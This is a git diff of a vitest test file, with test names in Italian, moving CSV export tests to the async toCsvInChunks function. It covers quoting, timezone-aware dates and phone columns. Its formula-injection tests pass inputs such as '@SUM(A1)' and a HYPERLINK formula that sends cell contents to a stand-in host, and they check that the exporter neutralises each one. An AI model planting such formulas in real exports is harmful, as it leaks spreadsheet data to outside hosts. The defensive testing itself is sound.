@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { toCsv, toCsvInChunks } from "./csv";
+import { toCsvInChunks } from "./csv";
 
 type Row = { id: number; name: string | null; active: boolean; note: string | null; createdAt: Date };
 
@@ -11,9 +11,9 @@ const columns = [
     { header: "Creato il", value: (row: Row) => row.createdAt },
 ];
 
-describe("toCsv", () => {
-    it("scrive intestazione e righe separate da punto e virgola, terminate da CRLF", () => {
-        const csv = toCsv<Row>(
+describe("toCsvInChunks: formato", () => {
+    it("scrive intestazione e righe separate da punto e virgola, terminate da CRLF", async () => {
+        const csv = await toCsvInChunks<Row>(
             [{ id: 1, name: "Mario", active: true, note: null, createdAt: new Date("2026-01-01T10:00:00.000Z") }],
             columns
         );
@@ -21,8 +21,8 @@ describe("toCsv", () => {
         expect(csv).toBe("﻿ID;Nome;Attivo;Note;Creato il\r\n1;Mario;Sì;;2026-01-01T10:00:00.000Z\r\n");
     });
 
-    it("mette tra virgolette i campi con punto e virgola, virgolette o a-capo, raddoppiando le virgolette interne", () => {
-        const csv = toCsv<Row>(
+    it("mette tra virgolette i campi con punto e virgola, virgolette o a-capo, raddoppiando le virgolette interne", async () => {
+        const csv = await toCsvInChunks<Row>(
             [
                 {
                     id: 2,
@@ -46,8 +46,8 @@ describe("toCsv", () => {
     it.each([
         ["Rossi; Mario", '"Rossi; Mario"'],
         ["Rossi, Mario", "Rossi, Mario"],
-    ])("scrive %j come %j", (name, expected) => {
-        const csv = toCsv<Row>(
+    ])("scrive %j come %j", async (name, expected) => {
+        const csv = await toCsvInChunks<Row>(
             [{ id: 4, name, active: true, note: null, createdAt: new Date("2026-01-04T00:00:00.000Z") }],
             columns
         );
@@ -55,8 +55,8 @@ describe("toCsv", () => {
         expect(csv.split("\r\n")[1]).toBe(`4;${expected};Sì;;2026-01-04T00:00:00.000Z`);
     });
 
-    it("un valore null o undefined diventa una cella vuota", () => {
-        const csv = toCsv<Row>(
+    it("un valore null o undefined diventa una cella vuota", async () => {
+        const csv = await toCsvInChunks<Row>(
             [{ id: 3, name: null, active: true, note: null, createdAt: new Date("2026-01-03T00:00:00.000Z") }],
             columns
         );
@@ -64,62 +64,67 @@ describe("toCsv", () => {
         expect(csv.split("\r\n")[1]).toBe("3;;Sì;;2026-01-03T00:00:00.000Z");
     });
 
-    it("senza righe scrive solo l'intestazione", () => {
-        expect(toCsv<Row>([], columns)).toBe("﻿ID;Nome;Attivo;Note;Creato il\r\n");
+    it("senza righe scrive solo l'intestazione", async () => {
+        expect(await toCsvInChunks<Row>([], columns)).toBe("﻿ID;Nome;Attivo;Note;Creato il\r\n");
     });
     describe("testi che un foglio di calcolo leggerebbe come formula", () => {
         const noteColumn = [{ header: "Note", value: (row: { note: string | number | null }) => row.note }];
-        const cellOf = (note: string | number | null) => toCsv([{ note }], noteColumn).split("\r\n")[1];
+        const cellOf = async (note: string | number | null) =>
+            (await toCsvInChunks([{ note }], noteColumn)).split("\r\n")[1];
 
         it.each(["=1+1", "+39 333 1234567", "-2+3", "@SUM(A1)", "\tcmd", "\r=1+1"])(
             "antepone un apostrofo a %j",
-            (note) => {
-                expect(cellOf(note).replace(/^"|"$/g, "")).toMatch(/^'/);
+            async (note) => {
+                expect((await cellOf(note)).replace(/^"|"$/g, "")).toMatch(/^'/);
             }
         );
 
-        it("neutralizza anche un campo che va tra virgolette", () => {
-            expect(cellOf('=HYPERLINK("http://x.example/?d="&A2,"clic")')).toBe(
+        it("neutralizza anche un campo che va tra virgolette", async () => {
+            expect(await cellOf('=HYPERLINK("http://x.example/?d="&A2,"clic")')).toBe(
                 '"\'=HYPERLINK(""http://x.example/?d=""&A2,""clic"")"'
             );
         });
 
-        it.each(["-5.00", "+12", "42", "3.5"])("lascia intatto il numero scritto come testo %j", (note) => {
-            expect(cellOf(note)).toBe(note);
+        it.each(["-5.00", "+12", "42", "3.5"])("lascia intatto il numero scritto come testo %j", async (note) => {
+            expect(await cellOf(note)).toBe(note);
         });
 
-        it("lascia intatti i numeri veri e i testi che non iniziano con un carattere di formula", () => {
-            expect(cellOf(-5)).toBe("-5");
-            expect(cellOf("Mario = Rossi")).toBe("Mario = Rossi");
+        it("lascia intatti i numeri veri e i testi che non iniziano con un carattere di formula", async () => {
+            expect(await cellOf(-5)).toBe("-5");
+            expect(await cellOf("Mario = Rossi")).toBe("Mario = Rossi");
         });
     });
 
     describe("date nel fuso del laboratorio", () => {
-        const dateOf = (createdAt: Date, timeZone?: string) =>
-            toCsv<Row>([{ id: 1, name: null, active: true, note: null, createdAt }], columns, { timeZone })
+        const dateOf = async (createdAt: Date, timeZone?: string) =>
+            (
+                await toCsvInChunks<Row>([{ id: 1, name: null, active: true, note: null, createdAt }], columns, {
+                    timeZone,
+                })
+            )
                 .split("\r\n")[1]
                 .split(";")[4];
 
-        it("scrive la data e l'ora del fuso, non l'istante UTC", () => {
+        it("scrive la data e l'ora del fuso, non l'istante UTC", async () => {
             // 22:30 UTC del 21 settembre sono le 00:30 del 22 a Roma (ora legale).
-            expect(dateOf(new Date("2026-09-21T22:30:00.000Z"), "Europe/Rome")).toBe("2026-09-22 00:30");
+            expect(await dateOf(new Date("2026-09-21T22:30:00.000Z"), "Europe/Rome")).toBe("2026-09-22 00:30");
         });
 
-        it("segue l'ora solare in inverno e non scrive mai le 24", () => {
-            expect(dateOf(new Date("2026-01-15T23:05:00.000Z"), "Europe/Rome")).toBe("2026-01-16 00:05");
-            expect(dateOf(new Date("2026-01-15T23:05:00.000Z"), "UTC")).toBe("2026-01-15 23:05");
+        it("segue l'ora solare in inverno e non scrive mai le 24", async () => {
+            expect(await dateOf(new Date("2026-01-15T23:05:00.000Z"), "Europe/Rome")).toBe("2026-01-16 00:05");
+            expect(await dateOf(new Date("2026-01-15T23:05:00.000Z"), "UTC")).toBe("2026-01-15 23:05");
         });
 
-        it("segue il cambio dell'ora al minuto giusto, in tutte e due le direzioni", () => {
+        it("segue il cambio dell'ora al minuto giusto, in tutte e due le direzioni", async () => {
             // 29 marzo 2026: alle 01:00 UTC Roma passa da +1 a +2.
-            expect(dateOf(new Date("2026-03-29T00:59:00.000Z"), "Europe/Rome")).toBe("2026-03-29 01:59");
-            expect(dateOf(new Date("2026-03-29T01:00:00.000Z"), "Europe/Rome")).toBe("2026-03-29 03:00");
+            expect(await dateOf(new Date("2026-03-29T00:59:00.000Z"), "Europe/Rome")).toBe("2026-03-29 01:59");
+            expect(await dateOf(new Date("2026-03-29T01:00:00.000Z"), "Europe/Rome")).toBe("2026-03-29 03:00");
             // 25 ottobre 2026: alle 01:00 UTC torna a +1, e le 02:xx locali capitano due volte.
-            expect(dateOf(new Date("2026-10-25T00:59:00.000Z"), "Europe/Rome")).toBe("2026-10-25 02:59");
-            expect(dateOf(new Date("2026-10-25T01:00:00.000Z"), "Europe/Rome")).toBe("2026-10-25 02:00");
+            expect(await dateOf(new Date("2026-10-25T00:59:00.000Z"), "Europe/Rome")).toBe("2026-10-25 02:59");
+            expect(await dateOf(new Date("2026-10-25T01:00:00.000Z"), "Europe/Rome")).toBe("2026-10-25 02:00");
         });
 
-        it("coincide con Intl su un anno intero, anche nei fusi da :30 e :45", () => {
+        it("coincide con Intl su un anno intero, anche nei fusi da :30 e :45", async () => {
             const formatters = new Map<string, Intl.DateTimeFormat>();
             const reference = (date: Date, timeZone: string) => {
                 let formatter = formatters.get(timeZone);
@@ -145,50 +150,56 @@ describe("toCsv", () => {
             for (const timeZone of ["Europe/Rome", "America/New_York", "Australia/Lord_Howe", "Asia/Kathmandu"]) {
                 for (let instant = start; instant < start + 366 * 24 * 3600 * 1000; instant += step) {
                     const date = new Date(instant + 37_000);
-                    expect(dateOf(date, timeZone)).toBe(reference(date, timeZone));
+                    expect(await dateOf(date, timeZone)).toBe(reference(date, timeZone));
                 }
             }
         });
 
-        it("senza fuso resta l'istante ISO in UTC", () => {
-            expect(dateOf(new Date("2026-09-21T22:30:00.000Z"))).toBe("2026-09-21T22:30:00.000Z");
+        it("senza fuso resta l'istante ISO in UTC", async () => {
+            expect(await dateOf(new Date("2026-09-21T22:30:00.000Z"))).toBe("2026-09-21T22:30:00.000Z");
         });
     });
 
     describe("colonne di testo (telefoni)", () => {
-        const phoneOf = (phone: string) =>
-            toCsv<{ phone: string }>([{ phone }], [{ header: "Tel", value: (row) => row.phone, asText: true }]).split(
-                "\r\n"
-            )[1];
+        const phoneOf = async (phone: string) =>
+            (
+                await toCsvInChunks<{ phone: string }>(
+                    [{ phone }],
+                    [{ header: "Tel", value: (row) => row.phone, asText: true }]
+                )
+            ).split("\r\n")[1];
 
         it.each([
             ["0612345678", '"=""0612345678"""'],
             ["333 1234567", '"=""333 1234567"""'],
             ["+39 333 1234567", '"=""+39 333 1234567"""'],
             ["06 1234567 - 333 1234567", '"=""06 1234567 - 333 1234567"""'],
-        ])("scrive %j come formula di testo costante", (phone, expected) => {
-            expect(phoneOf(phone)).toBe(expected);
+        ])("scrive %j come formula di testo costante", async (phone, expected) => {
+            expect(await phoneOf(phone)).toBe(expected);
         });
 
-        it("non fa mai passare una formula vera dietro la scorciatoia dei telefoni", () => {
-            expect(phoneOf('=HYPERLINK("http://x.example")')).toBe(`"'=HYPERLINK(""http://x.example"")"`);
-            expect(phoneOf('1"&A1&"')).toBe('"1""&A1&"""');
+        it("non fa mai passare una formula vera dietro la scorciatoia dei telefoni", async () => {
+            expect(await phoneOf('=HYPERLINK("http://x.example")')).toBe(`"'=HYPERLINK(""http://x.example"")"`);
+            expect(await phoneOf('1"&A1&"')).toBe('"1""&A1&"""');
         });
 
-        it("lascia com'è un testo che non è un numero, come N/D", () => {
-            expect(phoneOf("N/D")).toBe("N/D");
+        it("lascia com'è un testo che non è un numero, come N/D", async () => {
+            expect(await phoneOf("N/D")).toBe("N/D");
         });
 
-        it("una colonna senza asText non cambia", () => {
+        it("una colonna senza asText non cambia", async () => {
             expect(
-                toCsv<{ phone: string }>([{ phone: "0612345678" }], [{ header: "Tel", value: (r) => r.phone }])
+                await toCsvInChunks<{ phone: string }>(
+                    [{ phone: "0612345678" }],
+                    [{ header: "Tel", value: (r) => r.phone }]
+                )
             ).toContain("\r\n0612345678\r\n");
         });
     });
 });
 
 describe("toCsvInChunks", () => {
-    it("scrive lo stesso file di toCsv, anche oltre un blocco di righe", async () => {
+    it("oltre un blocco scrive ogni riga una volta, in ordine, con un solo BOM e una sola intestazione", async () => {
         const rows: Row[] = Array.from({ length: 2_345 }, (_, index) => ({
             id: index + 1,
             name: index % 7 === 0 ? null : `Cliente "${index}"; via Roma`,
@@ -196,14 +207,14 @@ describe("toCsvInChunks", () => {
             note: index % 11 === 0 ? "=SOMMA(A1)" : null,
             createdAt: new Date(Date.UTC(2026, 2, 28) + index * 37 * 60_000),
         }));
-
-        expect(await toCsvInChunks(rows, columns, { timeZone: "Europe/Rome" })).toBe(
-            toCsv(rows, columns, { timeZone: "Europe/Rome" })
+        const options = { timeZone: "Europe/Rome" };
+        // Il riferimento: ogni riga scritta da sola, quindi senza confini di blocco.
+        const header = await toCsvInChunks<Row>([], columns);
+        const lines = await Promise.all(
+            rows.map(async (row) => (await toCsvInChunks([row], columns, options)).slice(header.length))
         );
-    });
 
-    it("senza righe scrive solo l'intestazione", async () => {
-        expect(await toCsvInChunks<Row>([], columns)).toBe(toCsv<Row>([], columns));
+        expect(await toCsvInChunks(rows, columns, options)).toBe(header + lines.join(""));
     });
 
     it("lascia passare altro lavoro fra un blocco e l'altro", async () => {
